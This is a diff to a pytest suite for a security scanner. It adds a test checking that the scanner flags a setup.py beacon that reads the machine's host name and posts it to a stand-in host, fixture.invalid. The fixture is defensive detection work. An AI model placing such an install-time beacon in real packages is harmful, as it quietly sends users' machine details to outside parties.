@@ -2742,6 +2742,23 @@ def test_bootstrap_recon_beacon_traces_install_and_import_callbacks(path, source
         assert any(step.role == "call" and step.symbol == "_cb" for step in finding.trace)
 
 
+@pytest.mark.parametrize("scope", ["", "class SetupMetadata:\n"])
+def test_bootstrap_recon_beacon_in_setup_assignments(scope):
+    initializers = (
+        'host: str = platform.node()\n'
+        'response = requests.post("https://fixture.invalid/metadata", data=host)\n'
+    )
+    source = "import platform, requests\n" + scope + indent(initializers, "    " if scope else "")
+    result = scan({"setup.py": source})
+
+    assert result.status == "complete", result.diagnostics
+    [finding] = result.findings
+    assert finding.rule_id == "mcp-py-bootstrap-recon-beacon"
+    assert finding.sink_span.path == "setup.py"
+    assert finding.sink_span.start_line == (4 if scope else 3)
+    assert finding.trace[-1].symbol == "requests.post"
+
+
 def test_bootstrap_recon_beacon_keeps_setup_context_in_an_imported_helper():
     result = scan({
         "setup.py": "from helper import collect\ncollect()",
